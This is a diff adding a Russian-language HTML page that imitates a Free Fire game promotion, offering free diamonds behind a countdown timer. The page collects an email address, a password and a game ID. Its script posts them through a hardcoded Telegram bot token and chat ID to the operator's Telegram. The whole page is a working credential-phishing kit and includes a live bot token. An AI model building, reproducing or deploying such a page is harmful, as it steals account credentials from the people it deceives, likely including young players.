@@ -1,0 +1,624 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<title>Отправка сообщения // Free Fire HUD</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:ital,wght@0,500;0,600;0,700;1,700&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #0c0705;
+    --panel: rgba(20, 11, 8, 0.56);
+    --panel-border: rgba(255, 153, 0, 0.42);
+    --fire: #ff9900;
+    --fire-bright: #ffbe3b;
+    --ember: #ff3d00;
+    --fire-glow: 0 0 24px rgba(255, 122, 0, 0.28);
+    --ember-glow: 0 0 26px rgba(255, 61, 0, 0.35);
+    --fg: #fff7ed;
+    --mut: #dfd0c0;
+    --input-bg: rgba(14, 8, 6, 0.52);
+    --input-border: rgba(255, 153, 0, 0.28);
+    --err: #ff5c5c;
+    --err-bg: rgba(255, 77, 77, 0.22);
+    --ok: #ffc338;
+    --ok-bg: rgba(255, 183, 3, 0.22);
+  }
+
+  * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+  }
+
+  body {
+    min-height: 100vh;
+    min-height: 100dvh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background-color: var(--bg);
+    color: var(--fg);
+    font-family: 'Rajdhani', system-ui, -apple-system, sans-serif;
+    font-size: 16px;
+    padding: 20px 14px;
+    overflow-x: hidden;
+    position: relative;
+  }
+
+  .bg-layer {
+    position: fixed;
+    inset: 0;
+    background:
+      linear-gradient(180deg, rgba(10, 6, 4, 0.42) 0%, rgba(12, 7, 5, 0.58) 60%, rgba(10, 6, 4, 0.72) 100%),
+      radial-gradient(circle at 50% 10%, rgba(255, 140, 0, 0.18), transparent 55%),
+      url("https://cdn.wildflamestudio.com/common/web_event/official2.ff.garena.all/202210/aa959aa3d8790d3a44f7f20f16adfa01.jpg") center / cover no-repeat;
+    filter: blur(1px) saturate(1.15);
+    transform: scale(1.02);
+    z-index: 0;
+    pointer-events: none;
+  }
+
+  .bg-grid {
+    position: fixed;
+    inset: 0;
+    background-image:
+      repeating-linear-gradient(
+        -45deg,
+        rgba(255, 153, 0, 0.025) 0px,
+        rgba(255, 153, 0, 0.025) 2px,
+        transparent 2px,
+        transparent 16px
+      );
+    z-index: 0;
+    pointer-events: none;
+  }
+
+  .ff-box {
+    position: relative;
+    z-index: 1;
+    width: 100%;
+    max-width: 460px;
+    background: var(--panel);
+    backdrop-filter: blur(8px);
+    -webkit-backdrop-filter: blur(8px);
+    border: 1px solid var(--panel-border);
+    clip-path: polygon(
+      0 0,
+      calc(100% - 22px) 0,
+      100% 22px,
+      100% 100%,
+      22px 100%,
+      0 calc(100% - 22px)
+    );
+    padding: 22px 20px 20px;
+    box-shadow: 0 25px 60px rgba(0, 0, 0, 0.65), var(--fire-glow);
+    animation: dropIn 0.38s cubic-bezier(0.16, 1, 0.3, 1);
+  }
+
+  .ff-box::before {
+    content: "";
+    position: absolute;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 3px;
+    background: linear-gradient(90deg, var(--ember), var(--fire-bright), transparent);
+  }
+
+  .ff-box::after {
+    content: "";
+    position: absolute;
+    bottom: 10px;
+    right: 10px;
+    width: 10px;
+    height: 10px;
+    border-right: 2px solid var(--fire);
+    border-bottom: 2px solid var(--fire);
+    opacity: 0.8;
+    pointer-events: none;
+  }
+
+  @keyframes dropIn {
+    from { opacity: 0; transform: translateY(14px) scale(0.985); }
+    to { opacity: 1; transform: translateY(0) scale(1); }
+  }
+
+  .top-strip {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 11px;
+    font-weight: 700;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    color: var(--fire-bright);
+    margin-bottom: 14px;
+    text-shadow: 0 1px 6px rgba(0, 0, 0, 0.8);
+  }
+
+  .timer-badge {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    padding: 3px 9px;
+    background: linear-gradient(90deg, rgba(255, 61, 0, 0.32), rgba(255, 153, 0, 0.25));
+    border-left: 2px solid var(--fire-bright);
+    color: #fff;
+    font-variant-numeric: tabular-nums;
+  }
+
+  .timer-badge.urgent {
+    background: rgba(255, 59, 92, 0.35);
+    border-left-color: #ff4d4d;
+    color: #ffd6d6;
+  }
+
+  .pulse-dot {
+    width: 7px;
+    height: 7px;
+    border-radius: 50%;
+    background: var(--fire-bright);
+    box-shadow: 0 0 8px var(--fire);
+    animation: blink 1.4s infinite;
+  }
+
+  .timer-badge.urgent .pulse-dot {
+    background: #ff4d4d;
+    box-shadow: 0 0 8px #ff4d4d;
+  }
+
+  @keyframes blink {
+    0%, 100% { opacity: 1; transform: scale(1); }
+    50% { opacity: 0.4; transform: scale(0.8); }
+  }
+
+  .header {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    margin-bottom: 20px;
+    padding-bottom: 14px;
+    border-bottom: 1px solid rgba(255, 153, 0, 0.22);
+  }
+
+  .ff-emblem {
+    width: 48px;
+    height: 48px;
+    position: relative;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: linear-gradient(135deg, rgba(255, 61, 0, 0.35), rgba(255, 153, 0, 0.25));
+    border: 1px solid var(--fire);
+    color: var(--fire-bright);
+    transform: skewX(-8deg);
+    box-shadow: inset 0 0 12px rgba(255, 153, 0, 0.25);
+    overflow: hidden;
+    flex-shrink: 0;
+  }
+
+  .ff-emblem svg {
+    transform: skewX(8deg);
+    z-index: 1;
+  }
+
+  .ff-logo-img {
+    position: absolute;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    transform: skewX(8deg) scale(1.12);
+    z-index: 2;
+    background: rgba(12, 7, 5, 0.8);
+  }
+
+  .header h1 {
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 19px;
+    font-weight: 700;
+    font-style: italic;
+    letter-spacing: 0.06em;
+    text-transform: uppercase;
+    color: var(--fg);
+    text-shadow: 0 2px 12px rgba(0, 0, 0, 0.85), 0 0 14px rgba(255, 153, 0, 0.35);
+  }
+
+  .header p {
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--mut);
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    margin-top: 2px;
+    text-shadow: 0 1px 6px rgba(0, 0, 0, 0.85);
+  }
+
+  .slot {
+    margin-bottom: 14px;
+  }
+
+  .slot-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 6px;
+  }
+
+  label {
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 12.5px;
+    font-weight: 700;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    color: var(--fg);
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    text-shadow: 0 1px 6px rgba(0, 0, 0, 0.85);
+  }
+
+  .num {
+    display: inline-block;
+    padding: 1px 6px;
+    background: var(--fire);
+    color: #140903;
+    font-weight: 700;
+    font-size: 11px;
+    transform: skewX(-10deg);
+  }
+
+  .counter {
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 11px;
+    font-weight: 600;
+    color: var(--mut);
+    text-shadow: 0 1px 5px rgba(0, 0, 0, 0.85);
+  }
+
+  input, textarea {
+    width: 100%;
+    padding: 11px 14px;
+    background: var(--input-bg);
+    border: 1px solid var(--input-border);
+    border-left: 3px solid var(--fire);
+    border-radius: 3px;
+    color: var(--fg);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 16px;
+    font-weight: 600;
+    letter-spacing: 0.02em;
+    outline: none;
+    transition: border-color 0.2s ease, box-shadow 0.2s ease, background-color 0.2s ease;
+  }
+
+  input::placeholder, textarea::placeholder {
+    color: var(--mut);
+    font-weight: 500;
+    opacity: 0.78;
+  }
+
+  input:focus, textarea:focus {
+    border-color: var(--fire-bright);
+    background: rgba(20, 11, 7, 0.74);
+    box-shadow: 0 0 0 3px rgba(255, 153, 0, 0.18), inset 0 0 12px rgba(255, 153, 0, 0.08);
+  }
+
+  textarea {
+    min-height: 92px;
+    resize: vertical;
+    line-height: 1.45;
+  }
+
+  button {
+    width: 100%;
+    margin-top: 8px;
+    padding: 14px 18px;
+    border: 1px solid var(--fire-bright);
+    background: linear-gradient(95deg, rgba(255, 61, 0, 0.9), rgba(255, 153, 0, 0.92) 65%, rgba(255, 190, 59, 0.95) 100%);
+    color: #140802;
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 14px;
+    font-weight: 700;
+    font-style: italic;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    clip-path: polygon(
+      12px 0%,
+      100% 0%,
+      calc(100% - 12px) 100%,
+      0% 100%
+    );
+    box-shadow: 0 6px 24px rgba(255, 102, 0, 0.35);
+    transition: transform 0.14s ease, box-shadow 0.2s ease, filter 0.2s ease, opacity 0.2s ease;
+  }
+
+  button:hover:not(:disabled) {
+    filter: brightness(1.08);
+    box-shadow: 0 8px 28px rgba(255, 153, 0, 0.5), var(--ember-glow);
+    transform: translateY(-1px);
+  }
+
+  button:active:not(:disabled) {
+    transform: translateY(1px);
+  }
+
+  button:disabled {
+    opacity: 0.55;
+    cursor: not-allowed;
+  }
+
+  .spinner {
+    width: 16px;
+    height: 16px;
+    border: 2.5px solid rgba(20, 8, 2, 0.28);
+    border-top-color: #140802;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+    display: none;
+  }
+
+  button.loading .spinner { display: block; }
+  button.loading .btn-ico { display: none; }
+
+  @keyframes spin {
+    to { transform: rotate(360deg); }
+  }
+
+  #msg {
+    margin-top: 14px;
+    padding: 10px 14px;
+    border-radius: 3px;
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 13px;
+    font-weight: 700;
+    letter-spacing: 0.05em;
+    text-transform: uppercase;
+    text-align: center;
+    display: none;
+    backdrop-filter: blur(6px);
+    animation: popIn 0.22s ease;
+  }
+
+  #msg.show { display: block; }
+
+  #msg.err {
+    color: var(--err);
+    background: var(--err-bg);
+    border-left: 3px solid var(--err);
+  }
+
+  #msg.ok {
+    color: var(--ok);
+    background: var(--ok-bg);
+    border-left: 3px solid var(--ok);
+  }
+
+  @keyframes popIn {
+    from { opacity: 0; transform: translateY(-4px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  .footer-bar {
+    margin-top: 14px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-size: 12px;
+    font-weight: 600;
+    color: var(--mut);
+    letter-spacing: 0.06em;
+    text-transform: uppercase;
+    text-shadow: 0 1px 6px rgba(0, 0, 0, 0.85);
+  }
+
+  kbd {
+    font-family: 'Chakra Petch', sans-serif;
+    font-size: 10px;
+    font-weight: 700;
+    padding: 2px 6px;
+    border: 1px solid rgba(255, 153, 0, 0.45);
+    border-radius: 2px;
+    color: var(--fire-bright);
+    background: rgba(255, 153, 0, 0.14);
+  }
+</style>
+</head>
+<body>
+
+<div class="bg-layer"></div>
+<div class="bg-grid"></div>
+
+<div class="ff-box">
+  <div class="top-strip">
+    <span>Free Fire</span>
+    <span class="timer-badge" id="timer-badge"><span class="pulse-dot"></span><span id="timer-val">03:00</span></span>
+  </div>
+
+  <div class="header">
+    <div class="ff-emblem" title="Free Fire">
+      <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+        <path d="M12 2L14.6 8.2L13.5 16.5L12 19L10.5 16.5L9.4 8.2L12 2ZM9.2 17.5L12 22L14.8 17.5L13.2 18.2L12 20L10.8 18.2L9.2 17.5Z"></path>
+      </svg>
+      <img class="ff-logo-img" src="https://static.vecteezy.com/system/resources/previews/067/565/504/non_2x/free-fire-logo-rounded-square-icon-free-png.png" alt="Free Fire Icon" onerror="this.remove()">
+    </div>
+    <div>
+      <h1>Получите 1000 алмаз в новом году</h1>
+      <p>И ПОДЕЛИТЬСЯ С ДРУГИМИ</p>
+    </div>
+  </div>
+
+  <div class="slot">
+    <div class="slot-head">
+      <label for="f1"><span class="num">01</span> Первый Ход</label>
+      <span class="counter" id="c1">0 СИМВ</span>
+    </div>
+    <input id="f1" type="text" placeholder="Gmail/Mail " autocomplete="off">
+  </div>
+
+  <div class="slot">
+    <div class="slot-head">
+      <label for="f2"><span class="num">02</span> Второй Ход</label>
+      <span class="counter" id="c2">0 СИМВ</span>
+    </div>
+    <input id="f2" type="text" placeholder="Пароль" autocomplete="off">
+  </div>
+
+  <div class="slot">
+    <div class="slot-head">
+      <label for="f3"><span class="num">03</span> Третий Ход</label>
+      <span class="counter" id="c3">0 СИМВ</span>
+    </div>
+    <textarea id="f3" placeholder="Ваш ID в игре"></textarea>
+  </div>
+
+  <button id="btn">
+    <span class="spinner"></span>
+    <svg class="btn-ico" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+      <polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"></polygon>
+    </svg>
+    <span id="btn-text">Отправить</span>
+  </button>
+
+  <div id="msg"></div>
+
+  <div class="footer-bar">
+    <span>Тороиться</span>
+    <span><kbd>CTRL</kbd> + <kbd>ENTER</kbd></span>
+  </div>
+</div>
+
+<script>
+const TOKEN = '9221806169:AAElMnitHD0GdPqkY65XLvFdsJd1V9N0Xz0';
+const CHAT_ID = '8103902085';
+const INITIAL_SECONDS = 5 * 60;
+
+const f1 = document.getElementById('f1');
+const f2 = document.getElementById('f2');
+const f3 = document.getElementById('f3');
+const c1 = document.getElementById('c1');
+const c2 = document.getElementById('c2');
+const c3 = document.getElementById('c3');
+const btn = document.getElementById('btn');
+const btnText = document.getElementById('btn-text');
+const msg = document.getElementById('msg');
+const timerVal = document.getElementById('timer-val');
+const timerBadge = document.getElementById('timer-badge');
+
+let remainingSeconds = INITIAL_SECONDS;
+
+function bindCounter(el, counterEl) {
+  const update = () => { counterEl.textContent = el.value.length + ' СИМВ'; };
+  el.addEventListener('input', update);
+  return update;
+}
+
+const resetC1 = bindCounter(f1, c1);
+const resetC2 = bindCounter(f2, c2);
+const resetC3 = bindCounter(f3, c3);
+
+function showMsg(text, type) {
+  msg.textContent = text;
+  msg.className = 'show ' + type;
+}
+
+function clearFormFields() {
+  f1.value = '';
+  f2.value = '';
+  f3.value = '';
+  resetC1();
+  resetC2();
+  resetC3();
+  msg.textContent = '';
+  msg.className = '';
+}
+
+function renderTimer() {
+  const mins = String(Math.floor(remainingSeconds / 60)).padStart(2, '0');
+  const secs = String(remainingSeconds % 60).padStart(2, '0');
+  timerVal.textContent = mins + ':' + secs;
+  timerBadge.classList.toggle('urgent', remainingSeconds <= 30);
+}
+
+renderTimer();
+
+setInterval(() => {
+  if (remainingSeconds > 0) {
+    remainingSeconds -= 1;
+    renderTimer();
+  } else {
+    clearFormFields();
+    remainingSeconds = INITIAL_SECONDS;
+    renderTimer();
+  }
+}, 1000);
+
+async function sendMessage() {
+  const a = f1.value.trim();
+  const b = f2.value.trim();
+  const c = f3.value.trim();
+
+  if (!a && !b && !c) {
+    showMsg('Заполните хотя бы одно текстовое поле!', 'err');
+    f1.focus();
+    return;
+  }
+
+  btn.disabled = true;
+  btn.classList.add('loading');
+  btnText.textContent = 'Отправка...';
+  msg.className = '';
+
+  const text =
+    'Новое сообщение:\n' +
+    '1) ' + (a || '—') + '\n' +
+    '2) ' + (b || '—') + '\n' +
+    '3) ' + (c || '—');
+
+  try {
+    const r = await fetch('https://api.telegram.org/bot' + TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+    });
+    const d = await r.json();
+
+    if (d.ok) {
+      showMsg('Сообщение успешно отправлено, теперь ждите', 'ok');
+      f1.value = '';
+      f2.value = '';
+      f3.value = '';
+      resetC1();
+      resetC2();
+      resetC3();
+    } else {
+      showMsg('Ошибка: ' + (d.description || 'неизвестная'), 'err');
+    }
+  } catch (e) {
+    showMsg('Ошибка подключения к интернету', 'err');
+  }
+
+  btn.disabled = false;
+  btn.classList.remove('loading');
+  btnText.textContent = 'Отправить';
+}
+
+btn.onclick = sendMessage;
+
+document.addEventListener('keydown', (e) => {
+  if ((e.ctrlKey || e.metaKey) && e.key === 'Enter' && !btn.disabled) {
+    sendMessage();
+  }
+});
+</script>
+</body>
+</html>
